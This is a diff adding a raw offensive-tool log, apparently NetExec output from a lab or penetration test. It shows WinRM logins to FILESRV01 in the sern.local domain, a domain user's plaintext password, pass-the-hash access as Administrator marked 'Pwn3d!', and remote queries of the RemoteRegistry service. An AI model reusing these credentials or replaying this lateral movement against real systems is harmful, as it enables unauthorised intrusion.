@@ -1,0 +1,35 @@
+WINRM                    10.1.31.172     5985   FILESRV01        [*] Windows Server 2022 Build 20348 (name:FILESRV01) (domain:sern.local) 
+WINRM                    10.1.31.172     5985   FILESRV01        [+] sern.local\nae:ChipmunKid314 (Pwn3d!)
+WINRM                    10.1.31.172     5985   FILESRV01        [+] Executed command (shell type: powershell)
+WINRM                    10.1.31.172     5985   FILESRV01        [-] Cannot find any service with service name 'RemoteRegistry'.
+WINRM                    10.1.31.172     5985   FILESRV01        [SC] OpenService FAILED 5:
+WINRM                    10.1.31.172     5985   FILESRV01        
+WINRM                    10.1.31.172     5985   FILESRV01        Access is denied.
+WINRM                    10.1.31.172     5985   FILESRV01        [*] Windows Server 2022 Build 20348 (name:FILESRV01) (domain:sern.local) 
+WINRM                    10.1.31.172     5985   FILESRV01        [+] FILESRV01\Administrator:<REDACTED_32HEX> (Pwn3d!)
+WINRM                    10.1.31.172     5985   FILESRV01        [*] Windows Server 2022 Build 20348 (name:FILESRV01) (domain:sern.local) 
+WINRM                    10.1.31.172     5985   FILESRV01        [+] FILESRV01\Administrator:<REDACTED_32HEX> (Pwn3d!)
+WINRM                    10.1.31.172     5985   FILESRV01        [+] Executed command (shell type: powershell)
+WINRM                    10.1.31.172     5985   FILESRV01        
+WINRM                    10.1.31.172     5985   FILESRV01        
+WINRM                    10.1.31.172     5985   FILESRV01        Name      : RemoteRegistry
+WINRM                    10.1.31.172     5985   FILESRV01        Status    : Stopped
+WINRM                    10.1.31.172     5985   FILESRV01        StartType : Automatic
+WINRM                    10.1.31.172     5985   FILESRV01        
+WINRM                    10.1.31.172     5985   FILESRV01        
+WINRM                    10.1.31.172     5985   FILESRV01        
+WINRM                    10.1.31.172     5985   FILESRV01        [SC] QueryServiceConfig SUCCESS
+WINRM                    10.1.31.172     5985   FILESRV01        
+WINRM                    10.1.31.172     5985   FILESRV01        SERVICE_NAME: RemoteRegistry
+WINRM                    10.1.31.172     5985   FILESRV01                TYPE               : 20  WIN32_SHARE_PROCESS
+WINRM                    10.1.31.172     5985   FILESRV01                START_TYPE         : 2   AUTO_START
+WINRM                    10.1.31.172     5985   FILESRV01                ERROR_CONTROL      : 1   NORMAL
+WINRM                    10.1.31.172     5985   FILESRV01                BINARY_PATH_NAME   : C:\Windows\system32\svchost.exe -k localService -p
+WINRM                    10.1.31.172     5985   FILESRV01                LOAD_ORDER_GROUP   :
+WINRM                    10.1.31.172     5985   FILESRV01                TAG                : 0
+WINRM                    10.1.31.172     5985   FILESRV01                DISPLAY_NAME       : Remote Registry
+WINRM                    10.1.31.172     5985   FILESRV01                DEPENDENCIES       : RPCSS
+WINRM                    10.1.31.172     5985   FILESRV01                SERVICE_START_NAME : NT AUTHORITY\LocalService
+WINRM                    10.1.31.172     5985   FILESRV01        
+WINRM                    10.1.31.172     5985   FILESRV01        HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\RemoteRegistry
+WINRM                    10.1.31.172     5985   FILESRV01            Start    REG_DWORD    0x2
